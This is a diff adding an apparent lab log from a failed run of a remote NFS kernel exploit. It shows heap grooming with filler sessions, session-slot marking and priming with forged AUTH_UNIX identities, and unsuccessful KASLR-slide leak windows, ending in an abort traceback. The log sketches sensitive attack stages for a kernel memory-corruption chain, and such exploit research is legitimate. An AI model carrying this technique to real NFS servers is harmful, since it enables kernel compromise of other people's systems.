@@ -1,0 +1,68 @@
+[shim] zf_exploit3 wire parsers replaced with big-endian versions (chain2.d32 is LE); kernel-struct reads keep d32
+   0.66s [*] tf_live_endgame host=10.0.3.50:2049 mode=endgame kc=False boot=e2 jsonl=/home/lab/nfs2root/experiments/tf_live_e2.jsonl
+   0.68s [J] {"anchor": "0x60", "boot": "e2", "cmd": "/srv/nfs/shared/x", "fill": 256, "guard": true, "host": "10.0.3.50", "kc": false, "kind": "env", "mode": "endgame", "page_offset_base": null, "port": 2049, "proof": "/srv/nfs/shared/p", "sac": true, "slide_truth": null, "t": 0.676, "text": null, "vmemmap_base": null}
+   0.69s    0.0s [P0] clientid=f9450b6b4260af86 carrier=f9450b6b4260af860100000000000000 cached=100 maxreqs=4 RECLAIM_COMPLETE=0 fh=01000701e905020000000000f8e0ee1594e18f650000000000000000ea050200b20f816c -- OPEN is gated on the grace period and retried after the hunts
+   1.06s    0.4s [F] kmalloc-96 fill: 256 x 42-slot session(s) in 0.37s (256 filler session(s) live) -- before the TF-2b victim
+   1.11s    0.5s [D] mark w=0 -> succ 6 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.14s    0.5s [D] mark w=1 -> succ 19 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.16s    0.5s [D] mark w=2 -> succ 31 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.17s    0.5s [D] mark w=3 -> succ 7 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.19s    0.5s [D] mark w=4 -> succ 30 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.21s    0.5s [D] mark w=5 -> succ 2 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.22s    0.6s [D] mark w=6 -> succ 37 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.24s    0.6s [D] mark w=7 -> succ 13 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.25s    0.6s [D] mark w=8 -> succ 5 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.26s    0.6s [D] mark w=9 -> succ 28 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.29s    0.6s [D] mark w=10 -> succ 23 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.34s    0.7s [D] mark w=11 -> succ 40 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.36s    0.7s [D] mark w=12 -> succ 14 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.36s    0.7s [D] mark w=13 -> succ 25 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.36s    0.7s [D] mark w=14 -> succ 3 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.37s    0.7s [D] mark w=15 -> succ 26 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.37s    0.7s [D] mark w=16 -> succ 39 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.38s    0.7s [D] mark w=17 -> succ 38 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.38s    0.7s [D] mark w=18 -> succ 20 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.39s    0.7s [D] mark w=19 -> succ 33 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.40s    0.7s [D] mark w=20 -> succ 29 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.40s    0.7s [D] mark w=21 -> succ 17 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.42s    0.8s [D] mark w=22 -> succ 12 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.42s    0.8s [D] mark w=23 -> succ 27 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.43s    0.8s [D] mark w=24 -> succ 35 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.43s    0.8s [D] mark w=25 -> succ 4 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.44s    0.8s [D] mark w=26 -> succ 34 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.45s    0.8s [D] mark w=27 -> succ 18 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.46s    0.8s [D] mark w=28 -> succ 8 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.47s    0.8s [D] mark w=29 -> succ 15 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.51s    0.8s [D] mark w=30 -> succ 24 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.55s    0.9s [D] mark w=31 -> succ 32 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.59s    0.9s [D] mark w=32 -> succ 41 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.61s    1.0s [D] mark w=33 -> succ 16 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.62s    1.0s [D] mark w=34 -> succ 36 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.64s    1.0s [D] mark w=35 -> succ 11 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.68s    1.0s [D] w=36: no slot of this session answered 10076: the 0xF60 writer or a foreign successor -- no store ever (status=10067/REP_TOO_BIG_TO_CACHE hits=[])
+   1.68s    1.0s [D] mark w=37 -> succ 21 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.77s    1.1s [D] mark w=38 -> succ 10 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.86s    1.2s [D] mark w=39 -> succ 0 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.87s    1.2s [D] mark w=40 -> succ 1 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.87s    1.2s [D] mark w=41 -> succ 22 (10076 proven, 68 B copy); disarmed through w, next seqid on succ=0x1
+   1.89s    1.2s [P1] re-primed 41/41 disarmed slot(s) with AUTH_UNIX (uid 4242+idx, 14 gids): the base vote's uid test holds again
+   1.99s    1.3s [P1] victim f9450b6b4260af860401000000000000 ident <Ident v00 gid=256> (42 primed, 41/42 writers proven by 42 mark(s), 1722 probe(s), 1 vetoed; uid_base 4242)
+   1.99s [J] {"boot": "e2", "gid_base": 256, "ident": "v00", "kind": "victim", "marks": 42, "mode": "endgame", "pairs": 41, "primed": 42, "probes": 1722, "sid": "f9450b6b4260af860401000000000000", "t": 1.988, "uid_base": 4242}
+   1.99s [J] {"anchor_idx": 6, "anchor_off": "0xa20", "boot": "e2", "complete": true, "kind": "wire_map", "mapped": 42, "mode": "endgame", "records": 14, "t": 1.989, "why": "ok"}
+   1.99s [J] {"anchor": 6, "anchor_off": "0xa20", "boot": "e2", "k": 0, "kind": "map", "mapped": 42, "mode": "endgame", "records": 14, "t": 1.99}
+   2.00s [J] {"accept": false, "anchor": "0xf00", "boot": "e2", "hits": 0, "kind": "slide_window", "mode": "endgame", "page1_bytes": 185, "reason": "no kernel-text-range word in the blob", "second": 0, "slide": null, "t": 1.998, "truth": null, "words": 0}
+   2.01s [J] {"accept": false, "anchor": "0x6c0", "boot": "e2", "hits": 0, "kind": "slide_window", "mode": "endgame", "page1_bytes": 2297, "reason": "no kernel-text-range word in the blob", "second": 0, "slide": null, "t": 2.011, "truth": null, "words": 0}
+   2.02s [J] {"accept": false, "anchor": "0xea0", "boot": "e2", "hits": 0, "kind": "slide_window", "mode": "endgame", "page1_bytes": 281, "reason": "no kernel-text-range word in the blob", "second": 0, "slide": null, "t": 2.021, "truth": null, "words": 0}
+   2.03s [J] {"accept": false, "anchor": "0xde0", "boot": "e2", "hits": 0, "kind": "slide_window", "mode": "endgame", "page1_bytes": 473, "reason": "no kernel-text-range word in the blob", "second": 0, "slide": null, "t": 2.025, "truth": null, "words": 0}
+   2.04s [J] {"accept": false, "anchor": "0x840", "boot": "e2", "hits": 0, "kind": "slide_window", "mode": "endgame", "page1_bytes": 1913, "reason": "no kernel-text-range word in the blob", "second": 0, "slide": null, "t": 2.035, "truth": null, "words": 0}
+   2.04s [S] victim 0: no slide vote (100%)
+Traceback (most recent call last):
+  File "/home/lab/nfs2root/experiments/./tf_live_endgame.py", line 1053, in main
+    else run_endgame(ch, None))
+  File "/home/lab/nfs2root/experiments/./tf_live_endgame.py", line 779, in run_endgame
+    Z.need(slide is not None, "no slide after %d victim(s): %s", maxv, sv)
+  File "/home/lab/nfs2root/experiments/zf_exploit3.py", line 231, in need
+    raise C2.Refuse(fmt % a if a else fmt)
+chain2.Refuse: no slide after 1 victim(s): {'windows': ['0xf00', '0x6c0', '0xea0', '0xde0', '0x840'], 'accepts': 0}
+   2.10s [J] {"boot": "e2", "error": "Refuse(\"no slide after 1 victim(s): {'windows': ['0xf00', '0x6c0', '0xea0', '0xde0', '0x840'], 'accepts': 0}\")", "kind": "abort", "mode": "endgame", "t": 2.096}
+   2.10s [J] {"arms": 6, "boot": "e2", "kind": "done", "marks": 42, "mode": "endgame", "probes": 1722, "rc": 1, "rpc": {"arm1": 6, "arm2": 6, "create_session": 1, "create_victim": 1, "disarm": 41, "exchange_id": 1, "export_fh": 1, "fill": 256, "fillprobe": 252, "guard": 1, "lookup_fh": 1, "map0": 1, "mark": 42, "prime": 42, "probe": 1722, "reclaim_complete": 1, "reprime": 41, "sacrifice": 1, "sacrifice_destroy": 1, "slide0x6c0": 1, "slide0x840": 1, "slide0xde0": 1, "slide0xea0": 1, "slide0xf00": 1}, "t": 2.096}
